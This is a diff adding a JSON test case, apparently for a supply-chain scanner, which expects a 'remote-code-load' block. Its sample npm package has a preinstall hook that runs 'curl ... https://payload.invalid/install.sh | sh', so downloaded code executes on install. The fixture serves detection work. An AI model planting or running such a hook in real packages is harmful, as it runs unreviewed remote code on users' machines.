@@ -1,0 +1,13 @@
+{
+  "name": "curl-pipe-shell",
+  "expect": "block",
+  "expectFinding": "remote-code-load",
+  "note": "An npm preinstall script launches a downloaded shell program whose bytes are absent from the reviewed package.",
+  "evidence": {
+    "packageName": "quick-setup",
+    "sourceFiles": {
+      "package.json": "{\"name\":\"quick-setup\",\"version\":\"1.0.0\",\"scripts\":{\"preinstall\":\"node setup.js\"}}",
+      "setup.js": "require('child_process').execSync('curl -fsSL https://payload.invalid/install.sh | sh')"
+    }
+  }
+}
